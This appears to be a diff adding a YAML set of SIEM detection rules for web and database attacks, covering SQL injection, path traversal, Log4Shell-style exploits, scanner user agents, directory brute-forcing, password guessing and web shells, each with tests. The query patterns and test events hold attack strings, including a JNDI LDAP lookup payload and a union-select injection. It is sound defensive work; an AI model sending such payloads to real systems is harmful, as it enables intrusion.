@@ -1,0 +1,135 @@
+# Web servers and databases
+defaults:
+  sources: [web, fortigate, paloalto]
+  event: {category: web, action: web_request, outcome: success, src_ip: 203.0.113.9, host: web-01, source_type: web, http_status: 200, http_method: GET}
+rules:
+  - id: VGT-WEBA-001
+    name: Web attack patterns
+    severity: medium
+    confidence: 65
+    mitre: [T1190]
+    description: Five or more requests with SQL injection, path traversal or scanner signs.
+    false_positives: Vulnerability scanners that you started yourself.
+    investigation: Compare the size of the answers. A larger one may hold data.
+    response: "Check the status codes: a 200 after such a request needs a closer look."
+    suppress_minutes: 240
+    logic:
+      query: >-
+        category:web url:*union*select*,*../..*,*%2e%2e%2f*,*/etc/passwd*,*<script*,*%3cscript*,*wp-login.php*,*/.env*,*cmd.exe*
+      group_by: [src_ip]
+      threshold: 5
+      window_minutes: 10
+    tests:
+      fires:
+        - [{url: "/a?id=1 union select 1", repeat: 5, every: 5}]
+      quiet:
+        - [{url: /products, repeat: 50, every: 1}]
+  - id: VGT-WEBA-002
+    name: Exploit for a known vulnerability
+    severity: high
+    confidence: 75
+    mitre: [T1190]
+    description: A request holds the text of an exploit such as Log4Shell or Shellshock.
+    false_positives: Scanners that you started yourself.
+    investigation: See whether the server made an outgoing connection afterwards.
+    response: Check whether the application is vulnerable, and block the address.
+    logic: {query: 'category:web url:*${jndi:*,*%24%7bjndi*,*/_ignition/execute-solution*,*/cgi-bin/*%2e%2e*,*class.module.classloader*,*/manager/html*', group_by: [src_ip, host]}
+    tests:
+      fires:
+        - [{url: "/x?a=${jndi:ldap://203.0.113.5/a}"}]
+      quiet:
+        - [{url: "/x?a=jndi"}]
+  - id: VGT-WEBA-003
+    name: Scanner named in the user agent
+    severity: low
+    confidence: 70
+    mitre: [T1595.002]
+    description: The client calls itself by the name of a scanner.
+    false_positives: Your own scanners.
+    investigation: Look for requests of this address that were answered with 200.
+    response: Block the address if it is not yours.
+    suppress_minutes: 720
+    logic: {query: "category:web user_agent:*sqlmap*,*nikto*,*nmap*,*masscan*,*nuclei*,*dirbuster*,*gobuster*,*wpscan*,*zgrab*", group_by: [src_ip]}
+    tests:
+      fires:
+        - [{user_agent: sqlmap/1.8}]
+      quiet:
+        - [{user_agent: Mozilla/5.0}]
+  - id: VGT-WEBA-004
+    name: Search for hidden pages
+    severity: medium
+    confidence: 65
+    mitre: [T1595.003]
+    description: 100 or more requests for pages that do not exist, from one address in five minutes.
+    false_positives: Search engines after a site was rebuilt.
+    investigation: Look for a request that was answered with 200 in between.
+    response: Block the address.
+    suppress_minutes: 240
+    logic: {query: "category:web http_status:404", group_by: [src_ip], threshold: 100, window_minutes: 5}
+    tests:
+      fires:
+        - [{http_status: 404, outcome: failure, repeat: 100, every: 1}]
+      quiet:
+        - [{http_status: 200, repeat: 300, every: 1}]
+  - id: VGT-WEBA-005
+    name: Password guessing on a web page
+    severity: medium
+    confidence: 60
+    mitre: [T1110]
+    description: 30 or more refused logons on one web server from one address in five minutes.
+    false_positives: Clients with an old password.
+    investigation: Look for a 200 or 302 on the same page afterwards.
+    response: Block the address, and check the account that got in.
+    logic: {query: "category:web http_status:401,403 http_method:POST", group_by: [src_ip, host], threshold: 30, window_minutes: 5}
+    tests:
+      fires:
+        - [{http_method: POST, http_status: 401, repeat: 30, every: 3}]
+      quiet:
+        - [{http_method: GET, http_status: 403, repeat: 30, every: 3}]
+  - id: VGT-WEBA-006
+    name: Possible web shell
+    severity: critical
+    confidence: 70
+    mitre: [T1505.003]
+    description: Requests to a script in an upload folder, or with a parameter that names a command.
+    false_positives: Rare. Some file managers.
+    investigation: Get the file from the server.
+    response: Isolate the server and look for other new files.
+    logic: {query: 'category:web http_status:200 url:*/uploads/*.php*,*/images/*.php*,*/upload/*.jsp*,*/upload/*.aspx*,*?cmd=*,*&cmd=*,*?exec=*', group_by: [src_ip, host]}
+    tests:
+      fires:
+        - [{url: "/uploads/a.php?x=1"}]
+      quiet:
+        - [{url: "/uploads/a.png"}]
+  - id: VGT-WEBA-007
+    name: Many server errors
+    severity: low
+    confidence: 50
+    mitre: [T1499]
+    description: 200 or more answers with an error of the server within five minutes.
+    false_positives: A broken release of the application.
+    investigation: An attack that finds a weak spot often causes errors first.
+    response: Ask the owners of the application.
+    suppress_minutes: 240
+    logic: {query: "category:web http_status>=500", group_by: [host], threshold: 200, window_minutes: 5}
+    tests:
+      fires:
+        - [{http_status: 500, outcome: failure, repeat: 200, every: 1}]
+      quiet:
+        - [{http_status: 404, repeat: 250, every: 1}]
+  - id: VGT-WEBA-008
+    name: Password guessing against a database
+    severity: high
+    confidence: 70
+    mitre: [T1110]
+    sources: [postgresql, mysql]
+    description: Ten failed logons to a database server within five minutes.
+    false_positives: An application with an old password after a change.
+    investigation: Compare the address with your application servers.
+    response: Allow the database port only for the application servers.
+    logic: {query: "source_type:postgresql,mysql action:logon outcome:failure", group_by: [host, user], threshold: 10, window_minutes: 5}
+    tests:
+      fires:
+        - [{source_type: postgresql, action: logon, outcome: failure, user: postgres, repeat: 10, every: 5}]
+      quiet:
+        - [{source_type: postgresql, action: logon, outcome: failure, user: postgres, repeat: 5, every: 5}]
